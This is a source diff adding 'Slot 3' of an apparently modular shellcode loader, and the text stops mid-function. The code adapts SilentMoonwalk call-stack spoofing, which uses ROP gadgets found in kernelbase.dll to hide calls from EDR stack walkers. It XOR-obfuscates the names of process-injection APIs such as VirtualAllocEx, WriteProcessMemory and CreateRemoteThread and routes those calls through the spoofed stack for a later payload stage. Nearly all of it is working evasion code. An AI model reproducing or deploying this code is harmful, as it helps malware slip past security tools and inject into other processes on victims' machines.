@@ -1,0 +1,628 @@
+// Slot 3: Call Stack Spoofing (SilentMoonwalk DESYNC) - Real Implementation
+// Desynchronizes stack unwinding from control flow using ROP gadgets so that
+// EDR stack walkers (RtlCaptureStackBackTrace / RtlVirtualUnwind) see only
+// legitimate frames inside kernelbase.dll while the real call executes on the
+// original stack. After the call returns, a pivot gadget restores RSP.
+//
+// Core engine adapted from SilentMoonwalk (BSD-3-Clause):
+//   Author: klezVirus - https://github.com/klezVirus/SilentMoonwalk
+// The spoof_call worker lives in templates/cpp/asm/desync_spoofer.asm and is
+// linked into combos that select this slot (see build_spoof.py).
+#include <windows.h>
+#include <winternl.h>
+#include <stdio.h>
+#include <intrin.h>
+
+#ifndef NTSTATUS
+typedef LONG NTSTATUS;
+#endif
+#ifndef NTAPI
+#define NTAPI __stdcall
+#endif
+
+// ---------------------------------------------------------------------------
+// SPOOFER layout MUST match desync_spoofer.asm exactly (all fields UINT64).
+// ---------------------------------------------------------------------------
+typedef struct {
+    UINT64 KernelBaseAddress;
+    UINT64 KernelBaseAddressEnd;
+    UINT64 RtlUserThreadStartAddress;
+    UINT64 BaseThreadInitThunkAddress;
+    UINT64 FirstFrameFunctionPointer;
+    UINT64 SecondFrameFunctionPointer;
+    UINT64 JmpRbxGadget;
+    UINT64 AddRspXGadget;
+    UINT64 FirstFrameSize;
+    UINT64 FirstFrameRandomOffset;
+    UINT64 SecondFrameSize;
+    UINT64 SecondFrameRandomOffset;
+    UINT64 JmpRbxGadgetFrameSize;
+    UINT64 AddRspXGadgetFrameSize;
+    UINT64 RtlUserThreadStartFrameSize;
+    UINT64 BaseThreadInitThunkFrameSize;
+    UINT64 StackOffsetWhereRbpIsPushed;
+    UINT64 JmpRbxGadgetRef;
+    UINT64 SpoofFunctionPointer;
+    UINT64 ReturnAddress;
+    UINT64 Nargs;
+    UINT64 Arg01;
+    UINT64 Arg02;
+    UINT64 Arg03;
+    UINT64 Arg04;
+    UINT64 Arg05;
+    UINT64 Arg06;
+    UINT64 Arg07;
+    UINT64 Arg08;
+} SPOOFER;
+
+extern "C" ULONG64 spoof_call(SPOOFER* cfg);
+
+// ---------------------------------------------------------------------------
+// Unwind metadata types (x64 .pdata parsing)
+// ---------------------------------------------------------------------------
+typedef union _SM_UNWIND_CODE {
+    struct {
+        UCHAR CodeOffset;
+        UCHAR UnwindOp : 4;
+        UCHAR OpInfo : 4;
+    };
+    USHORT FrameOffset;
+} SM_UNWIND_CODE, *PSM_UNWIND_CODE;
+
+typedef struct _SM_UNWIND_INFO {
+    UCHAR Version : 3;
+    UCHAR Flags : 5;
+    UCHAR SizeOfProlog;
+    UCHAR CountOfCodes;
+    UCHAR FrameRegister : 4;
+    UCHAR FrameOffset : 4;
+    SM_UNWIND_CODE UnwindCode[1];
+} SM_UNWIND_INFO, *PSM_UNWIND_INFO;
+
+typedef struct _SM_MIN_CTX {
+    DWORD64 Rax, Rcx, Rdx, Rbx, Rsp, Rbp, Rsi, Rdi;
+    DWORD64 R8, R9, R10, R11, R12, R13, R14, R15;
+    DWORD64 Rip, Reserved, StackSize;
+} SM_MIN_CTX;
+
+typedef struct _SM_RF { DWORD BeginAddress, EndAddress, UnwindData; } SM_RF, *PSM_RF;
+
+enum {
+    UWOP_PUSH_NONVOL = 0, UWOP_ALLOC_LARGE, UWOP_ALLOC_SMALL, UWOP_SET_FPREG,
+    UWOP_SAVE_NONVOL, UWOP_SAVE_NONVOL_BIG, UWOP_EPILOG, UWOP_SPARE_CODE,
+    UWOP_SAVE_XMM128, UWOP_SAVE_XMM128BIG, UWOP_PUSH_MACH_FRAME
+};
+enum { REG_RSP = 4, REG_RBP = 5 };
+#define SM_MAX_FRAMES 154
+#define SM_BIT_CHAIN(f) (((f) >> 2) & 1)
+
+static PSM_RF sm_pdata = NULL;
+static DWORD   sm_pdata_count = 0;
+static HMODULE sm_kbase = NULL;
+static SPOOFER sm_tpl;
+static BOOL    sm_ready = FALSE;
+
+static void* sm_memset(void* d, int c, size_t n) { return memset(d, c, n); }
+
+// Locate .pdata (exception directory) of a loaded module. For an in-memory
+// image, base + RVA is always valid.
+static PSM_RF sm_get_pdata(HMODULE base, DWORD* outSize) {
+    PIMAGE_DOS_HEADER dos = (PIMAGE_DOS_HEADER)base;
+    if (dos->e_magic != IMAGE_DOS_SIGNATURE) return NULL;
+    PIMAGE_NT_HEADERS nt = (PIMAGE_NT_HEADERS)((BYTE*)base + dos->e_lfanew);
+    if (nt->Signature != IMAGE_NT_SIGNATURE) return NULL;
+    IMAGE_DATA_DIRECTORY dd = nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXCEPTION];
+    if (!dd.VirtualAddress || !dd.Size) return NULL;
+    *outSize = dd.Size;
+    return (PSM_RF)((BYTE*)base + dd.VirtualAddress);
+}
+
+// Compute total stack frame size from UNWIND_INFO (chained info aware).
+static DWORD sm_frame_size(HMODULE base, PVOID unwindInfoAddr, DWORD* targetOffset) {
+    DWORD saveStackOffset = 0, backupStackOffset;
+    PSM_UNWIND_INFO ui = (PSM_UNWIND_INFO)unwindInfoAddr;
+    PSM_UNWIND_CODE uc = (PSM_UNWIND_CODE)ui->UnwindCode;
+    SM_MIN_CTX ctx; sm_memset(&ctx, 0, sizeof(ctx));
+    DWORD frameSize = 0, nodeIndex = 0, countOfCodes = ui->CountOfCodes;
+    BOOL setFpreg = FALSE;
+    *targetOffset = 0;
+    backupStackOffset = *targetOffset;
+
+    while (nodeIndex < countOfCodes) {
+        frameSize = 0;
+        switch (uc->UnwindOp) {
+        case UWOP_PUSH_NONVOL:
+            if (uc->OpInfo == REG_RSP && !setFpreg) return 0;
+            *targetOffset += 8;
+            break;
+        case UWOP_ALLOC_LARGE:
+            uc = (PSM_UNWIND_CODE)((PWORD)uc + 1);
+            nodeIndex++;
+            frameSize = uc->FrameOffset;
+            if (uc->OpInfo == 0) {
+                frameSize *= 8;
+            } else {
+                uc = (PSM_UNWIND_CODE)((PWORD)uc + 1);
+                nodeIndex++;
+                frameSize += uc->FrameOffset << 16;
+            }
+            *targetOffset += frameSize;
+            break;
+        case UWOP_ALLOC_SMALL:
+            *targetOffset += 8 * (uc->OpInfo + 1);
+            break;
+        case UWOP_SET_FPREG:
+            if (SM_BIT_CHAIN(ui->Flags)) return 0;
+            setFpreg = TRUE;
+            *targetOffset += (DWORD)(-0x10 * (int)ui->FrameOffset);
+            break;
+        case UWOP_SAVE_NONVOL:
+            if (uc->OpInfo == REG_RBP || uc->OpInfo == REG_RSP) return 0;
+            uc = (PSM_UNWIND_CODE)((PWORD)uc + 1);
+            nodeIndex++;
+            *((ULONG*)&ctx + uc->OpInfo) = *targetOffset + (DWORD)((PSM_UNWIND_CODE)((PWORD)uc + 1))->FrameOffset * 8;
+            break;
+        case UWOP_SAVE_NONVOL_BIG:
+            if (uc->OpInfo == REG_RBP || uc->OpInfo == REG_RSP) return 0;
+            *((ULONG*)&ctx + uc->OpInfo) = *targetOffset + (DWORD)((PSM_UNWIND_CODE)((PWORD)uc + 1))->FrameOffset;
+            *((ULONG*)&ctx + uc->OpInfo) += (DWORD)((PSM_UNWIND_CODE)((PWORD)uc + 2))->FrameOffset << 16;
+            uc = (PSM_UNWIND_CODE)((PWORD)uc + 2);
+            nodeIndex += 2;
+            break;
+        case UWOP_EPILOG:
+        case UWOP_SAVE_XMM128:
+            uc = (PSM_UNWIND_CODE)((PWORD)uc + 1);
+            nodeIndex++;
+            break;
+        case UWOP_SPARE_CODE:
+        case UWOP_SAVE_XMM128BIG:
+            uc = (PSM_UNWIND_CODE)((PWORD)uc + 2);
+            nodeIndex += 2;
+            break;
+        case UWOP_PUSH_MACH_FRAME:
+            *targetOffset += (uc->OpInfo == 0) ? 0x40 : 0x48;
+            break;
+        }
+        uc = (PSM_UNWIND_CODE)((PWORD)uc + 1);
+        nodeIndex++;
+    }
+
+    if (SM_BIT_CHAIN(ui->Flags)) {
+        nodeIndex = ui->CountOfCodes;
+        if (nodeIndex & 1) nodeIndex++;
+        PSM_RF chained = (PSM_RF)&ui->UnwindCode[nodeIndex];
+        return sm_frame_size(base, (PVOID)((UINT64)base + chained->UnwindData), targetOffset);
+    }
+    return setFpreg;
+}
+
+// Variant used by gadget search: ignores UWOP_SET_FPREG, returns raw size.
+static DWORD sm_frame_size_nofpreg(HMODULE base, PVOID unwindInfoAddr, DWORD* targetOffset) {
+    DWORD saveStackOffset = 0, backupStackOffset;
+    PSM_UNWIND_INFO ui = (PSM_UNWIND_INFO)unwindInfoAddr;
+    PSM_UNWIND_CODE uc = (PSM_UNWIND_CODE)ui->UnwindCode;
+    SM_MIN_CTX ctx; sm_memset(&ctx, 0, sizeof(ctx));
+    DWORD frameSize = 0, nodeIndex = 0, countOfCodes = ui->CountOfCodes;
+    *targetOffset = 0;
+    backupStackOffset = *targetOffset;
+
+    while (nodeIndex < countOfCodes) {
+        frameSize = 0;
+        switch (uc->UnwindOp) {
+        case UWOP_PUSH_NONVOL:
+            if (uc->OpInfo == REG_RSP) return 0;
+            *targetOffset += 8;
+            break;
+        case UWOP_ALLOC_LARGE:
+            uc = (PSM_UNWIND_CODE)((PWORD)uc + 1);
+            nodeIndex++;
+            frameSize = uc->FrameOffset;
+            if (uc->OpInfo == 0) frameSize *= 8;
+            else {
+                uc = (PSM_UNWIND_CODE)((PWORD)uc + 1);
+                nodeIndex++;
+                frameSize += uc->FrameOffset << 16;
+            }
+            *targetOffset += frameSize;
+            break;
+        case UWOP_ALLOC_SMALL:
+            *targetOffset += 8 * (uc->OpInfo + 1);
+            break;
+        case UWOP_SET_FPREG:
+            break;
+        case UWOP_SAVE_NONVOL:
+            if (uc->OpInfo == REG_RSP) return 0;
+            uc = (PSM_UNWIND_CODE)((PWORD)uc + 1);
+            nodeIndex++;
+            *((ULONG*)&ctx + uc->OpInfo) = *targetOffset + (DWORD)((PSM_UNWIND_CODE)((PWORD)uc + 1))->FrameOffset * 8;
+            saveStackOffset = *((ULONG*)&ctx + uc->OpInfo);
+            *targetOffset = backupStackOffset;
+            break;
+        case UWOP_SAVE_NONVOL_BIG:
+            if (uc->OpInfo == REG_RSP) return 0;
+            *((ULONG*)&ctx + uc->OpInfo) = *targetOffset + (DWORD)((PSM_UNWIND_CODE)((PWORD)uc + 1))->FrameOffset;
+            *((ULONG*)&ctx + uc->OpInfo) += (DWORD)((PSM_UNWIND_CODE)((PWORD)uc + 2))->FrameOffset << 16;
+            saveStackOffset = *((ULONG*)&ctx + uc->OpInfo);
+            *targetOffset = backupStackOffset;
+            uc = (PSM_UNWIND_CODE)((PWORD)uc + 2);
+            nodeIndex += 2;
+            break;
+        case UWOP_EPILOG:
+        case UWOP_SAVE_XMM128:
+            uc = (PSM_UNWIND_CODE)((PWORD)uc + 1);
+            nodeIndex++;
+            break;
+        case UWOP_SPARE_CODE:
+        case UWOP_SAVE_XMM128BIG:
+            uc = (PSM_UNWIND_CODE)((PWORD)uc + 2);
+            nodeIndex += 2;
+            break;
+        case UWOP_PUSH_MACH_FRAME:
+            *targetOffset += (uc->OpInfo == 0) ? 0x40 : 0x48;
+            break;
+        }
+        uc = (PSM_UNWIND_CODE)((PWORD)uc + 1);
+        nodeIndex++;
+    }
+
+    if (SM_BIT_CHAIN(ui->Flags)) {
+        nodeIndex = ui->CountOfCodes;
+        if (nodeIndex & 1) nodeIndex++;
+        PSM_RF chained = (PSM_RF)&ui->UnwindCode[nodeIndex];
+        return sm_frame_size_nofpreg(base, (PVOID)((UINT64)base + chained->UnwindData), targetOffset);
+    }
+    return *targetOffset;
+}
+
+// Finds a frame whose unwind pushes RBP; returns stack offset of the push.
+static DWORD sm_frame_size_rbp(HMODULE base, PVOID unwindInfoAddr, DWORD* targetOffset) {
+    DWORD saveStackOffset = 0, backupStackOffset;
+    PSM_UNWIND_INFO ui = (PSM_UNWIND_INFO)unwindInfoAddr;
+    PSM_UNWIND_CODE uc = (PSM_UNWIND_CODE)ui->UnwindCode;
+    SM_MIN_CTX ctx; sm_memset(&ctx, 0, sizeof(ctx));
+    DWORD frameSize = 0, nodeIndex = 0, countOfCodes = ui->CountOfCodes;
+    BOOL rbpPushed = FALSE;
+    *targetOffset = 0;
+    backupStackOffset = *targetOffset;
+
+    while (nodeIndex < countOfCodes) {
+        frameSize = 0;
+        switch (uc->UnwindOp) {
+        case UWOP_PUSH_NONVOL:
+            if (uc->OpInfo == REG_RSP) return 0;
+            if (uc->OpInfo == REG_RBP && rbpPushed) return 0;
+            else if (uc->OpInfo == REG_RBP) { saveStackOffset = *targetOffset; rbpPushed = TRUE; }
+            *targetOffset += 8;
+            break;
+        case UWOP_ALLOC_LARGE:
+            uc = (PSM_UNWIND_CODE)((PWORD)uc + 1);
+            nodeIndex++;
+            frameSize = uc->FrameOffset;
+            if (uc->OpInfo == 0) frameSize *= 8;
+            else {
+                uc = (PSM_UNWIND_CODE)((PWORD)uc + 1);
+                nodeIndex++;
+                frameSize += uc->FrameOffset << 16;
+            }
+            *targetOffset += frameSize;
+            break;
+        case UWOP_ALLOC_SMALL:
+            *targetOffset += 8 * (uc->OpInfo + 1);
+            break;
+        case UWOP_SET_FPREG:
+            return 0;
+        case UWOP_SAVE_NONVOL:
+            if (uc->OpInfo == REG_RSP) return 0;
+            else {
+                uc = (PSM_UNWIND_CODE)((PWORD)uc + 1);
+                nodeIndex++;
+                *((ULONG*)&ctx + uc->OpInfo) = *targetOffset + (DWORD)((PSM_UNWIND_CODE)((PWORD)uc + 1))->FrameOffset * 8;
+                if (uc->OpInfo != REG_RBP) { *targetOffset = backupStackOffset; break; }
+                if (rbpPushed) return 0;
+                rbpPushed = TRUE;
+                saveStackOffset = *((ULONG*)&ctx + uc->OpInfo);
+                *targetOffset = backupStackOffset;
+            }
+            break;
+        case UWOP_SAVE_NONVOL_BIG:
+            if (uc->OpInfo == REG_RSP) return 0;
+            *((ULONG*)&ctx + uc->OpInfo) = *targetOffset + (DWORD)((PSM_UNWIND_CODE)((PWORD)uc + 1))->FrameOffset;
+            *((ULONG*)&ctx + uc->OpInfo) += (DWORD)((PSM_UNWIND_CODE)((PWORD)uc + 2))->FrameOffset << 16;
+            if (uc->OpInfo != REG_RBP) { *targetOffset = backupStackOffset; break; }
+            if (rbpPushed) return 0;
+            saveStackOffset = *((ULONG*)&ctx + uc->OpInfo);
+            *targetOffset = backupStackOffset;
+            uc = (PSM_UNWIND_CODE)((PWORD)uc + 2);
+            nodeIndex += 2;
+            break;
+        case UWOP_EPILOG:
+        case UWOP_SAVE_XMM128:
+            uc = (PSM_UNWIND_CODE)((PWORD)uc + 1);
+            nodeIndex++;
+            break;
+        case UWOP_SPARE_CODE:
+        case UWOP_SAVE_XMM128BIG:
+            uc = (PSM_UNWIND_CODE)((PWORD)uc + 2);
+            nodeIndex += 2;
+            break;
+        case UWOP_PUSH_MACH_FRAME:
+            *targetOffset += (uc->OpInfo == 0) ? 0x40 : 0x48;
+            break;
+        }
+        uc = (PSM_UNWIND_CODE)((PWORD)uc + 1);
+        nodeIndex++;
+    }
+    if (SM_BIT_CHAIN(ui->Flags)) {
+        nodeIndex = ui->CountOfCodes;
+        if (nodeIndex & 1) nodeIndex++;
+        PSM_RF chained = (PSM_RF)&ui->UnwindCode[nodeIndex];
+        return sm_frame_size_rbp(base, (PVOID)((UINT64)base + chained->UnwindData), targetOffset);
+    }
+    return saveStackOffset;
+}
+
+// gadgetType 0 = JMP [RBX] (FF 23), 1 = ADD RSP,0x38 ; RET (48 83 C4 38 C3)
+#define SM_JMP_RBX_WORD   0x23FF
+#define SM_ADD_RSP_38_DW  0x38C48348
+
+static BOOL sm_find_gadget(DWORD gadgetType, PVOID* gadgetOut, UINT64* frameSizeOut) {
+    DWORD stackSize = 0;
+    DWORD gadgets = 0;
+    for (DWORD i = 0; i < sm_pdata_count; i++) {
+        UINT64 fnStart = (UINT64)sm_kbase + sm_pdata[i].BeginAddress;
+        UINT64 fnEnd   = (UINT64)sm_kbase + sm_pdata[i].EndAddress;
+        for (UINT64 j = fnStart; j + 5 <= fnEnd; j++) {
+            BOOL match = (gadgetType == 1)
+                ? (*(DWORD*)j == SM_ADD_RSP_38_DW && *(BYTE*)(j + 4) == 0xC3)
+                : (*(WORD*)j == SM_JMP_RBX_WORD);
+            if (!match) continue;
+            PSM_UNWIND_INFO ui = (PSM_UNWIND_INFO)((UINT64)sm_kbase + sm_pdata[i].UnwindData);
+            stackSize = 0;
+            DWORD status = sm_frame_size_nofpreg(sm_kbase, (PVOID)ui, &stackSize);
+            if (status == 0) continue;
+            gadgets++;
+            // skip == 0 -> first suitable gadget wins
+            *gadgetOut = (PVOID)j;
+            *frameSizeOut = stackSize;
+            return TRUE;
+        }
+    }
+    return FALSE;
+}
+
+// First frame: function with SET_FPREG unwind (suitable fake origin frame).
+static BOOL sm_find_first_frame(PVOID* fpOut, UINT64* sizeOut) {
+    DWORD stackSize = 0, suitable = 0;
+    for (DWORD i = 0; i < sm_pdata_count; i++) {
+        PSM_UNWIND_INFO ui = (PSM_UNWIND_INFO)((UINT64)sm_kbase + sm_pdata[i].UnwindData);
+        stackSize = 0;
+        DWORD status = sm_frame_size(sm_kbase, (PVOID)ui, &stackSize);
+        if (status == 0) continue;
+        suitable++;
+        *fpOut = (PVOID)((UINT64)sm_kbase + sm_pdata[i].BeginAddress);
+        *sizeOut = stackSize;
+        return TRUE;
+    }
+    return FALSE;
+}
+
+// Second frame: function that pushes RBP on stack.
+static BOOL sm_find_second_frame(PVOID* fpOut, UINT64* sizeOut, UINT64* rbpOffOut) {
+    DWORD stackSize = 0;
+    DWORD off = 0;
+    for (DWORD i = 0; i < sm_pdata_count; i++) {
+        PSM_UNWIND_INFO ui = (PSM_UNWIND_INFO)((UINT64)sm_kbase + sm_pdata[i].UnwindData);
+        stackSize = 0;
+        off = sm_frame_size_rbp(sm_kbase, (PVOID)ui, &stackSize);
+        if (off == 0) continue;
+        *fpOut = (PVOID)((UINT64)sm_kbase + sm_pdata[i].BeginAddress);
+        *sizeOut = stackSize;
+        *rbpOffOut = off;
+        return TRUE;
+    }
+    return FALSE;
+}
+
+// ---------------------------------------------------------------------------
+// Spoofed invocation
+// ---------------------------------------------------------------------------
+static ULONG64 sm_invoke_raw(SPOOFER* c) {
+    c->ReturnAddress = (UINT64)_AddressOfReturnAddress();
+    return spoof_call(c);
+}
+
+static ULONG64 sm_invoke(PVOID fn, int nargs, const PVOID* args) {
+    SPOOFER c = sm_tpl;
+    c.SpoofFunctionPointer = (UINT64)fn;
+    c.Nargs = (UINT64)nargs;
+    c.FirstFrameRandomOffset = (UINT64)rand();
+    c.SecondFrameRandomOffset = (UINT64)rand();
+    for (int i = 0; i < nargs && i < 8; i++) {
+        UINT64* slot = &c.Arg01 + i;
+        *slot = (UINT64)args[i];
+    }
+    return sm_invoke_raw(&c);
+}
+
+// ---------------------------------------------------------------------------
+// Resolved Win32 targets (kernel32) invoked through the spoofed stack
+// ---------------------------------------------------------------------------
+typedef LPVOID (WINAPI *pfn_va_ex2)(HANDLE, LPVOID, SIZE_T, DWORD, DWORD);
+typedef BOOL   (WINAPI *pfn_wpm2)(HANDLE, LPVOID, LPCVOID, SIZE_T, SIZE_T*);
+typedef BOOL   (WINAPI *pfn_vp_ex2)(HANDLE, LPVOID, SIZE_T, DWORD, PDWORD);
+typedef BOOL   (WINAPI *pfn_vf_ex2)(HANDLE, LPVOID, SIZE_T, DWORD);
+typedef LPVOID (WINAPI *pfn_va2)(LPVOID, SIZE_T, DWORD, DWORD);
+typedef BOOL   (WINAPI *pfn_vf2)(LPVOID, SIZE_T, DWORD);
+typedef DWORD  (WINAPI *pfn_gcpid)(void);
+typedef HANDLE (WINAPI *pfn_crt7)(HANDLE, LPVOID, SIZE_T, LPVOID, LPVOID, DWORD, LPDWORD);
+typedef HANDLE (WINAPI *pfn_op)(DWORD, BOOL, DWORD);
+typedef BOOL   (WINAPI *pfn_rpm3)(HANDLE, LPCVOID, LPVOID, SIZE_T, SIZE_T*);
+
+static pfn_va_ex2  g_va_ex  = NULL;
+static pfn_wpm2    g_wpm    = NULL;
+static pfn_vp_ex2  g_vp_ex  = NULL;
+static pfn_vf_ex2  g_vf_ex  = NULL;
+static pfn_va2     g_va     = NULL;
+static pfn_vf2     g_vf     = NULL;
+static pfn_gcpid   g_gcpid  = NULL;
+static pfn_crt7    g_crt    = NULL;
+static pfn_op      g_op     = NULL;
+static pfn_rpm3    g_rpm    = NULL;
+
+static LPVOID sp_alloc_buffer(HANDLE hp, SIZE_T sz, DWORD prot) {
+    PVOID a[] = { hp, NULL, (PVOID)sz, (PVOID)(ULONG_PTR)(MEM_COMMIT | MEM_RESERVE), (PVOID)(ULONG_PTR)prot };
+    return (LPVOID)sm_invoke((PVOID)g_va_ex, 5, a);
+}
+static BOOL sp_write_buffer(HANDLE hp, LPVOID dst, LPCVOID src, SIZE_T sz) {
+    SIZE_T wr = 0;
+    PVOID a[] = { hp, dst, (PVOID)src, (PVOID)sz, &wr };
+    return (BOOL)sm_invoke((PVOID)g_wpm, 5, a);
+}
+static BOOL sp_protect_buffer(HANDLE hp, LPVOID addr, SIZE_T sz, DWORD np, PDWORD op) {
+    PVOID a[] = { hp, addr, (PVOID)sz, (PVOID)(ULONG_PTR)np, op };
+    return (BOOL)sm_invoke((PVOID)g_vp_ex, 5, a);
+}
+static BOOL sp_free_buffer(HANDLE hp, LPVOID addr) {
+    PVOID a[] = { hp, addr, NULL, (PVOID)(ULONG_PTR)MEM_RELEASE };
+    return (BOOL)sm_invoke((PVOID)g_vf_ex, 4, a);
+}
+static LPVOID sp_alloc_local(SIZE_T sz, DWORD prot) {
+    PVOID a[] = { NULL, (PVOID)sz, (PVOID)(ULONG_PTR)(MEM_COMMIT | MEM_RESERVE), (PVOID)(ULONG_PTR)prot };
+    return (LPVOID)sm_invoke((PVOID)g_va, 4, a);
+}
+static BOOL sp_free_local(LPVOID addr) {
+    PVOID a[] = { addr, NULL, (PVOID)(ULONG_PTR)MEM_RELEASE };
+    return (BOOL)sm_invoke((PVOID)g_vf, 3, a);
+}
+static LPVOID sp_alloc_buffer_at(HANDLE hp, LPVOID base, SIZE_T sz, DWORD prot) {
+    PVOID a[] = { hp, base, (PVOID)sz, (PVOID)(ULONG_PTR)(MEM_COMMIT | MEM_RESERVE), (PVOID)(ULONG_PTR)prot };
+    return (LPVOID)sm_invoke((PVOID)g_va_ex, 5, a);
+}
+static HANDLE sp_spawn_thread(HANDLE hp, LPVOID fn, LPVOID param) {
+    DWORD tid = 0;
+    PVOID a[] = { hp, NULL, NULL, fn, param, NULL, &tid };
+    return (HANDLE)sm_invoke((PVOID)g_crt, 7, a);
+}
+static HANDLE sp_open_target(DWORD access, DWORD pid) {
+    PVOID a[] = { (PVOID)(ULONG_PTR)access, NULL, (PVOID)(ULONG_PTR)pid };
+    return (HANDLE)sm_invoke((PVOID)g_op, 3, a);
+}
+static BOOL sp_read_buffer(HANDLE hp, LPCVOID src, LPVOID dst, SIZE_T sz) {
+    SIZE_T rd = 0;
+    PVOID a[] = { hp, (PVOID)src, dst, (PVOID)sz, &rd };
+    return (BOOL)sm_invoke((PVOID)g_rpm, 5, a);
+}
+
+// "kernelbase.dll" - Key 0x5B (Bảng D)
+static const unsigned char enc_kbase[] = { 0x30,0x3e,0x29,0x35,0x3e,0x37,0x39,0x3a,0x28,0x3e,0x75,0x3f,0x37,0x37 };
+// API names - Key 0x5B
+static const unsigned char enc_va_ex[]  = { 0x0d,0x32,0x29,0x2f,0x2e,0x3a,0x37,0x1a,0x37,0x37,0x34,0x38,0x1e,0x23 };
+static const unsigned char enc_wpm[]    = { 0x0c,0x29,0x32,0x2f,0x3e,0x0b,0x29,0x34,0x38,0x3e,0x28,0x28,0x16,0x3e,0x36,0x34,0x29,0x22 };
+static const unsigned char enc_vp_ex[]  = { 0x0d,0x32,0x29,0x2f,0x2e,0x3a,0x37,0x0b,0x29,0x34,0x2f,0x3e,0x38,0x2f,0x1e,0x23 };
+static const unsigned char enc_vf_ex[]  = { 0x0d,0x32,0x29,0x2f,0x2e,0x3a,0x37,0x1d,0x29,0x3e,0x3e,0x1e,0x23 };
+static const unsigned char enc_va[]     = { 0x0d,0x32,0x29,0x2f,0x2e,0x3a,0x37,0x1a,0x37,0x37,0x34,0x38 };
+static const unsigned char enc_vf[]     = { 0x0d,0x32,0x29,0x2f,0x2e,0x3a,0x37,0x1d,0x29,0x3e,0x3e };
+static const unsigned char enc_gcpid[]  = { 0x1c,0x3e,0x2f,0x18,0x2e,0x29,0x29,0x3e,0x35,0x2f,0x0b,0x29,0x34,0x38,0x3e,0x28,0x28,0x12,0x3f };
+static const unsigned char enc_crt[]    = { 0x18,0x29,0x3e,0x3a,0x2f,0x3e,0x09,0x3e,0x36,0x34,0x2f,0x3e,0x0f,0x33,0x29,0x3e,0x3a,0x3f };
+static const unsigned char enc_op[]     = { 0x14,0x2b,0x3e,0x35,0x0b,0x29,0x34,0x38,0x3e,0x28,0x28 };
+static const unsigned char enc_rpm[]    = { 0x09,0x3e,0x3a,0x3f,0x0b,0x29,0x34,0x38,0x3e,0x28,0x28,0x16,0x3e,0x36,0x34,0x29,0x22 };
+
+void run_stage_3(PayloadContext* ctx) {
+    DBG("[STAGE_3: Call Stack Spoofing (SilentMoonwalk DESYNC)]\n");
+
+#if HAS_SHELLCODE
+    if (!ctx->ready) { DBG("[DEBUG] Shellcode not ready\n"); return; }
+#endif
+
+    sm_kbase = resolve_module_handle(enc_kbase, sizeof(enc_kbase));
+    if (!sm_kbase) { DBG("[DEBUG] kernelbase.dll not found\n"); return; }
+
+    DWORD pdataSize = 0;
+    sm_pdata = sm_get_pdata(sm_kbase, &pdataSize);
+    if (!sm_pdata || pdataSize < sizeof(SM_RF)) {
+        DBG("[DEBUG] .pdata not found\n");
+        return;
+    }
+    sm_pdata_count = pdataSize / sizeof(SM_RF);
+    DBG("[DEBUG] kernelbase .pdata: %lu entries\n", sm_pdata_count);
+
+    sm_memset(&sm_tpl, 0, sizeof(sm_tpl));
+    sm_tpl.KernelBaseAddress = (UINT64)sm_kbase;
+    sm_tpl.KernelBaseAddressEnd = (UINT64)sm_kbase;
+
+    UINT64 stackSize = 0, rbpOff = 0;
+    if (!sm_find_first_frame((PVOID*)&sm_tpl.FirstFrameFunctionPointer, &sm_tpl.FirstFrameSize)) {
+        DBG("[DEBUG] No suitable first frame\n");
+        return;
+    }
+    if (!sm_find_second_frame((PVOID*)&sm_tpl.SecondFrameFunctionPointer, &sm_tpl.SecondFrameSize, &rbpOff)) {
+        DBG("[DEBUG] No suitable second frame\n");
+        return;
+    }
+    sm_tpl.StackOffsetWhereRbpIsPushed = rbpOff;
+    if (!sm_find_gadget(0, (PVOID*)&sm_tpl.JmpRbxGadget, &sm_tpl.JmpRbxGadgetFrameSize)) {
+        DBG("[DEBUG] JMP [RBX] gadget not found\n");
+        return;
+    }
+    if (!sm_find_gadget(1, (PVOID*)&sm_tpl.AddRspXGadget, &sm_tpl.AddRspXGadgetFrameSize)) {
+        DBG("[DEBUG] ADD RSP gadget not found\n");
+        return;
+    }
+
+    DBG("[DEBUG] Frames: first=0x%llX(0x%llX) second=0x%llX(0x%llX) rbpOff=0x%llX\n",
+        sm_tpl.FirstFrameFunctionPointer, sm_tpl.FirstFrameSize,
+        sm_tpl.SecondFrameFunctionPointer, sm_tpl.SecondFrameSize, rbpOff);
+    DBG("[DEBUG] Gadgets: jmpRbx=0x%llX(0x%llX) addRsp=0x%llX(0x%llX)\n",
+        sm_tpl.JmpRbxGadget, sm_tpl.JmpRbxGadgetFrameSize,
+        sm_tpl.AddRspXGadget, sm_tpl.AddRspXGadgetFrameSize);
+
+    srand(0xC0FFEE);
+    sm_tpl.FirstFrameRandomOffset = (UINT64)rand();
+    sm_tpl.SecondFrameRandomOffset = (UINT64)rand();
+
+    // Resolve Win32 targets for spoofed ctx primitives
+    g_va_ex = (pfn_va_ex2)resolve_core_api(enc_va_ex, sizeof(enc_va_ex));
+    g_wpm   = (pfn_wpm2)resolve_core_api(enc_wpm, sizeof(enc_wpm));
+    g_vp_ex = (pfn_vp_ex2)resolve_core_api(enc_vp_ex, sizeof(enc_vp_ex));
+    g_vf_ex = (pfn_vf_ex2)resolve_core_api(enc_vf_ex, sizeof(enc_vf_ex));
+    g_va    = (pfn_va2)resolve_core_api(enc_va, sizeof(enc_va));
+    g_vf    = (pfn_vf2)resolve_core_api(enc_vf, sizeof(enc_vf));
+    g_gcpid = (pfn_gcpid)resolve_core_api(enc_gcpid, sizeof(enc_gcpid));
+    g_crt   = (pfn_crt7)resolve_core_api(enc_crt, sizeof(enc_crt));
+    g_op    = (pfn_op)resolve_core_api(enc_op, sizeof(enc_op));
+    g_rpm   = (pfn_rpm3)resolve_core_api(enc_rpm, sizeof(enc_rpm));
+
+    if (!g_va_ex || !g_wpm || !g_vp_ex || !g_vf_ex || !g_va || !g_vf || !g_gcpid
+        || !g_crt || !g_op || !g_rpm) {
+        DBG("[DEBUG] Failed to resolve Win32 APIs\n");
+        return;
+    }
+
+    // Verification: spoof-call GetCurrentProcessId and compare with direct call
+    DWORD directPid = GetCurrentProcessId();
+    DWORD spoofPid = (DWORD)sm_invoke((PVOID)g_gcpid, 0, NULL);
+    DBG("[DEBUG] Spoofed GetCurrentProcessId = %lu (direct = %lu)\n", spoofPid, directPid);
+
+    if (spoofPid != directPid || spoofPid == 0) {
+        DBG("[DEBUG] FAILED: spoofed call returned wrong value\n");
+        return;
+    }
+
+    // Route all sensitive ctx primitives through the spoofed stack so that
+    // Slot 4 memory/process operations present desynced call stacks.
+    ctx->alloc_buffer      = sp_alloc_buffer;
+    ctx->write_buffer      = sp_write_buffer;
